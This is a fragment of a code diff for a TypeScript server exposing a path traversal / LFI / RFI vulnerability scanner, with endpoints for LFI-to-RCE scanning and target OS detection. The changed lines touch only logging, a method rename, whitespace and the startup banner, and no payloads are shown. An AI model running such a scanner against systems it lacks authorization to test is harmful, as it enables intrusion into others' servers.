           }
 
+          console.log(`[Path Traversal Scanner] Starting LFI-to-RCE scan on: ${body.targetUrl}`);
+
           const scanner = new PathTraversalScanner(body);
           const result = await scanner.lfiToRceScan();
-          const report = scanner.generateReport(result);
+          const report = scanner.generateVulnerabilities(result);
 
           return Response.json({
             success: true,
@@ -2160,7 +1893,7 @@ function startServer(port: number = 3045): void {
         // Detect target OS
         if (url.pathname === '/api/detect-os' && req.method === 'POST') {
           const body = await req.json() as { targetUrl: string };
-          
+
           if (!body.targetUrl) {
             return Response.json({
               success: false,
@@ -2176,7 +1909,7 @@ function startServer(port: number = 3045): void {
             success: true,
             data: {
               targetOS: os,
-              recommendations: os === TargetOS.UNKNOWN 
+              recommendations: os === TargetOS.UNKNOWN
                 ? 'Could not determine OS. Consider running full scan with both Unix and Windows payloads.'
                 : `Detected ${os} target. Optimizing payloads accordingly.`,
             },
@@ -2202,7 +1935,7 @@ function startServer(port: number = 3045): void {
         }, { status: 404, headers: corsHeaders });
 
       } catch (error) {
-        console.error('Server error:', error);
+        console.error('[Path Traversal Server Error]', error);
         return Response.json({
           success: false,
           error: error instanceof Error ? error.message : 'Internal server error',
@@ -2216,9 +1949,9 @@ function startServer(port: number = 3045): void {
 ╔═══════════════════════════════════════════════════════════════╗
 ║     Path Traversal / LFI / RFI Vulnerability Scanner         ║
 ║                                                               ║
-║     Version: 1.0.0                                            ║
-║     Port: ${port}                                                ║
-║     Total Payloads: ${new PayloadDatabase().getTotalCount()}+                              ║
+║     Version: 2.0.0 Production Ready                           ║
+║     Port: ${port.toString().padEnd(47)}║
+║     Total Payloads: ${new PayloadDatabase().getTotalCount().toString().padEnd(43)}║
 ║                                                               ║
 ║     Endpoints:                                                ║
 ║     GET  /health           - Service health                   ║
